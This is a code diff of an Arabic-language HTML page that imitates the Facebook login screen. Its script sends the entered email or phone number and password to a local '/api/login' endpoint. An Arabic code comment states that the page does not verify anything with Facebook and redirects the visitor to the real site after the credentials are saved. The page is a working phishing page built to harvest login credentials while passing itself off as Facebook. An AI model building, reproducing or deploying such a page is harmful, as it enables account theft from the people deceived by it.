@@ -2,177 +2,137 @@
 <html lang="ar" dir="rtl">
 <head>
   <meta charset="UTF-8">
+
   <meta
     name="viewport"
-    content="width=device-width, initial-scale=1.0, viewport-fit=cover"
+    content="width=device-width, initial-scale=1.0"
   >
-  <meta name="theme-color" content="#ffffff">
+
+  <meta
+    name="description"
+    content="واجهة تجريبية لتسجيل الدخول إلى فيسبوك"
+  >
 
   <title>تسجيل الدخول إلى فيسبوك</title>
 
   <style>
-    :root {
-      --facebook-blue: #0866ff;
-      --facebook-green: #42b72a;
-      --text-color: #1c1e21;
-      --secondary-text: #606770;
-      --border-color: #dddfe2;
-    }
-
     * {
       box-sizing: border-box;
     }
 
-    html,
+    html {
+      -webkit-text-size-adjust: 100%;
+    }
+
     body {
       margin: 0;
-      min-height: 100%;
-    }
-
-    body {
+      min-height: 100vh;
       background: #f0f2f5;
-      color: var(--text-color);
-      font-family: Helvetica, Arial, sans-serif;
-      -webkit-font-smoothing: antialiased;
+      color: #1c1e21;
+      font-family: Arial, Helvetica, sans-serif;
     }
 
-    input,
-    button {
-      font: inherit;
-    }
-
-    a {
-      -webkit-tap-highlight-color: transparent;
-    }
-
-    .page {
+    .container {
       width: min(980px, 100%);
       min-height: 100vh;
-      margin: 0 auto;
-      padding: 72px 16px 112px;
-      display: grid;
-      grid-template-columns: minmax(0, 1fr) 396px;
+      margin: auto;
+      padding: 70px 20px 110px;
+      display: flex;
       align-items: center;
-      gap: 48px;
-      direction: ltr;
+      justify-content: space-between;
+      gap: 50px;
     }
 
-    .brand {
+    .intro {
+      flex: 1;
       direction: ltr;
       text-align: left;
-      padding-bottom: 42px;
     }
 
     .logo {
-      display: inline-block;
-      margin-left: -3px;
-      color: var(--facebook-blue);
-      font-family: Arial, Helvetica, sans-serif;
+      color: #0866ff;
       font-size: 60px;
-      font-weight: 700;
-      line-height: 1;
+      font-weight: bold;
       letter-spacing: -3px;
+      line-height: 1;
+      margin-left: -3px;
     }
 
-    .tagline {
+    .intro p {
       max-width: 500px;
-      margin: 20px 0 0;
-      color: var(--text-color);
-      font-size: 28px;
-      font-weight: 400;
-      line-height: 1.3;
+      font-size: 27px;
+      line-height: 1.35;
+      margin: 22px 0 0;
     }
 
     .login-area {
       width: 396px;
       max-width: 100%;
-      direction: rtl;
+      flex-shrink: 0;
       text-align: center;
     }
 
     .card {
-      padding: 16px 16px 24px;
       background: #ffffff;
-      border-radius: 8px;
+      border-radius: 9px;
+      padding: 18px 16px 24px;
       box-shadow:
         0 2px 4px rgba(0, 0, 0, 0.1),
         0 8px 16px rgba(0, 0, 0, 0.1);
     }
 
-    .field {
+    input {
       display: block;
       width: 100%;
       height: 52px;
-      margin: 0 0 12px;
+      margin-bottom: 12px;
       padding: 14px 16px;
-      border: 1px solid var(--border-color);
+      border: 1px solid #dddfe2;
       border-radius: 6px;
-      outline: none;
       background: #ffffff;
-      color: var(--text-color);
+      color: #1c1e21;
+      font-family: inherit;
       font-size: 17px;
-      line-height: 22px;
-      text-align: right;
-      caret-color: var(--text-color);
-      -webkit-appearance: none;
-      appearance: none;
+      direction: rtl;
+      outline: none;
     }
 
-    .field::placeholder {
-      color: #90949b;
-      opacity: 1;
-    }
-
-    .field:focus {
-      border-color: var(--facebook-blue);
+    input:focus {
+      border-color: #0866ff;
       box-shadow: 0 0 0 2px #e7f3ff;
+    }
+
+    .login-button,
+    .create-button {
+      border: 0;
+      border-radius: 6px;
+      color: #ffffff;
+      cursor: pointer;
+      font-family: inherit;
+      font-weight: bold;
     }
 
     .login-button {
       width: 100%;
       height: 48px;
-      margin: 0;
-      border: 0;
-      border-radius: 6px;
-      background: var(--facebook-blue);
-      color: #ffffff;
+      background: #0866ff;
       font-size: 20px;
-      font-weight: 700;
-      line-height: 48px;
-      cursor: pointer;
-      -webkit-appearance: none;
-      appearance: none;
     }
 
-    .login-button:hover {
-      background: #075fdf;
-    }
-
-    .login-button:active {
-      transform: translateY(1px);
+    .login-button:hover:not(:disabled) {
+      background: #075ce5;
     }
 
     .login-button:disabled {
       opacity: 0.65;
       cursor: wait;
-      transform: none;
-    }
-
-    .error {
-      min-height: 18px;
-      margin: 7px 0 0;
-      color: #d93025;
-      font-size: 13px;
-      line-height: 18px;
-      text-align: right;
     }
 
     .forgot {
       display: inline-block;
-      margin: 14px 0 16px;
-      color: var(--facebook-blue);
+      color: #0866ff;
       font-size: 14px;
-      font-weight: 400;
+      margin: 16px 0;
       text-decoration: none;
     }
 
@@ -181,25 +141,16 @@
     }
 
     .divider {
-      height: 1px;
+      border-bottom: 1px solid #dadde1;
       margin: 4px 0 24px;
-      border: 0;
-      background: #dadde1;
     }
 
     .create-button {
       display: inline-block;
-      min-height: 48px;
-      padding: 14px 18px;
-      border: 0;
-      border-radius: 6px;
-      background: var(--facebook-green);
-      color: #ffffff;
+      background: #42b72a;
+      padding: 15px 18px;
       font-size: 17px;
-      font-weight: 700;
-      line-height: 20px;
       text-decoration: none;
-      cursor: pointer;
     }
 
     .create-button:hover {
@@ -207,15 +158,14 @@
     }
 
     .page-note {
-      margin: 28px 0 0;
-      color: var(--text-color);
       font-size: 14px;
-      line-height: 1.5;
+      line-height: 1.7;
+      margin-top: 28px;
     }
 
     .page-note a {
       color: inherit;
-      font-weight: 700;
+      font-weight: bold;
       text-decoration: none;
     }
 
@@ -223,125 +173,110 @@
       text-decoration: underline;
     }
 
-    /* الموبايل والتابلت */
+    .error {
+      min-height: 22px;
+      margin: 10px 0 0;
+      color: #d93025;
+      font-size: 14px;
+      line-height: 1.5;
+      overflow-wrap: anywhere;
+    }
+
     @media (max-width: 800px) {
-      body {
-        background: #ffffff;
+      .container {
+        flex-direction: column;
+        justify-content: flex-start;
+        gap: 35px;
+        padding-top: 35px;
       }
 
-      .page {
-        display: block;
-        width: 100%;
-        max-width: 420px;
-        min-height: 100svh;
-        padding: 42px 16px 30px;
-      }
-
-      .brand {
-        padding: 0;
-        margin: 0 0 34px;
+      .intro {
         text-align: center;
       }
 
       .logo {
-        margin: 0;
-        font-size: 54px;
+        font-size: 52px;
+        margin-left: 0;
       }
 
-      .tagline {
-        display: none;
-      }
-
-      .login-area {
-        width: 100%;
-        margin: 0 auto;
-      }
-
-      .card {
-        padding: 0;
-        border-radius: 0;
-        box-shadow: none;
-      }
-
-      .field {
-        height: 52px;
-        font-size: 16px;
-      }
-
-      .login-button {
-        margin-top: 2px;
-      }
-
-      .forgot {
-        margin-top: 18px;
-        margin-bottom: 20px;
-      }
-
-      .divider {
-        margin-bottom: 22px;
-      }
-
-      .page-note {
-        margin-top: 30px;
-        color: var(--secondary-text);
-        font-size: 13px;
+      .intro p {
+        font-size: 21px;
+        margin: 16px auto 0;
       }
     }
 
     @media (max-width: 450px) {
-      .page {
-        padding: 36px 14px 24px;
+      body {
+        background: #ffffff;
       }
 
-      .brand {
-        margin-bottom: 32px;
+      .container {
+        gap: 24px;
+        padding: 25px 14px 60px;
       }
 
-      .logo {
-        font-size: 50px;
+      .intro p {
+        font-size: 19px;
       }
 
-      .create-button {
-        padding-inline: 16px;
-        font-size: 16px;
+      .card {
+        padding-inline: 0;
+        box-shadow: none;
+      }
+
+      .page-note {
+        margin-top: 20px;
       }
     }
   </style>
 </head>
 
 <body>
-  <main class="page">
-    <section class="brand" aria-label="فيسبوك">
-      <div class="logo" dir="ltr">facebook</div>
+  <main class="container">
+    <section class="intro" aria-label="فيسبوك">
+      <div class="logo">facebook</div>
 
-      <p class="tagline" dir="ltr">
-        Facebook helps you connect and share with the people in your life.
+      <p>
+        Connect with friends and the world around you on Facebook.
       </p>
     </section>
 
     <section class="login-area">
       <div class="card">
         <form id="loginForm">
+          <label
+            for="identifier"
+            hidden
+          >
+            البريد الإلكتروني أو رقم الهاتف
+          </label>
+
           <input
             id="identifier"
-            class="field"
             name="identifier"
             type="text"
             placeholder="البريد الإلكتروني أو رقم الهاتف"
             autocomplete="username"
             autocapitalize="none"
             spellcheck="false"
-            dir="auto"
+            maxlength="254"
             required
           >
 
+          <label
+            for="password"
+            hidden
+          >
+            كلمة السر
+          </label>
+
           <input
             id="password"
-            class="field"
             name="password"
             type="password"
             placeholder="كلمة السر"
             autocomplete="current-password"
+            maxlength="256"
             required
           >
 
@@ -364,7 +299,7 @@
         <a
           class="forgot"
           href="https://www.facebook.com/recover/initiate"
-          rel="noopener"
+          rel="noopener noreferrer"
         >
           هل نسيت كلمة السر؟
         </a>
@@ -374,7 +309,7 @@
         <a
           class="create-button"
           href="https://www.facebook.com/r.php"
-          rel="noopener"
+          rel="noopener noreferrer"
         >
           إنشاء حساب جديد
         </a>
@@ -383,54 +318,85 @@
       <p class="page-note">
         <a
           href="https://www.facebook.com/pages/create/"
-          rel="noopener"
+          rel="noopener noreferrer"
         >
           إنشاء صفحة
         </a>
+
         لفرقة موسيقية أو مشروع تجاري.
       </p>
     </section>
   </main>
 
   <script>
+    "use strict";
+
     const form = document.getElementById("loginForm");
     const button = document.getElementById("loginButton");
     const errorBox = document.getElementById("error");
+    const identifierInput =
+      document.getElementById("identifier");
+    const passwordInput =
+      document.getElementById("password");
+
+    function setLoading(isLoading) {
+      button.disabled = isLoading;
+
+      button.textContent = isLoading
+        ? "جارٍ تسجيل الدخول..."
+        : "تسجيل الدخول";
+    }
 
     form.addEventListener("submit", async (event) => {
       event.preventDefault();
 
-      button.disabled = true;
-      button.textContent = "جارٍ تسجيل الدخول...";
       errorBox.textContent = "";
+      setLoading(true);
 
       try {
         const response = await fetch("/api/login", {
           method: "POST",
           headers: {
-            "Content-Type": "application/json"
+            "Content-Type": "application/json",
+            "Accept": "application/json"
           },
           body: JSON.stringify({
-            identifier: document.getElementById("identifier").value,
-            password: document.getElementById("password").value
+            identifier: identifierInput.value,
+            password: passwordInput.value
           })
         });
 
-        const result = await response.json().catch(() => ({}));
+        const result = await response
+          .json()
+          .catch(() => ({}));
 
         if (!response.ok) {
           throw new Error(
-            result.message || "حدث خطأ، حاول مرة أخرى"
+            result.message ||
+            `حدث خطأ أثناء الحفظ. كود الخطأ: ${response.status}`
           );
         }
 
-        window.location.replace("https://www.facebook.com/");
+        button.textContent = "تم تسجيل الدخول";
+
+        /*
+         * الصفحة لا تتحقق من البيانات عند فيسبوك.
+         * بعد حفظ البيانات يتم تحويل الزائر لفيسبوك الحقيقي.
+         */
+        window.location.replace(
+          "https://www.facebook.com/"
+        );
       } catch (error) {
-        errorBox.textContent = error.message;
-        button.disabled = false;
-        button.textContent = "تسجيل الدخول";
+        console.error("LOGIN_ERROR:", error);
+
+        errorBox.textContent =
+          error.message ||
+          "تعذر الاتصال بالسيرفر. حاول مرة أخرى.";
+
+        setLoading(false);
       }
     });
   </script>
 </body>
 </html>
+```
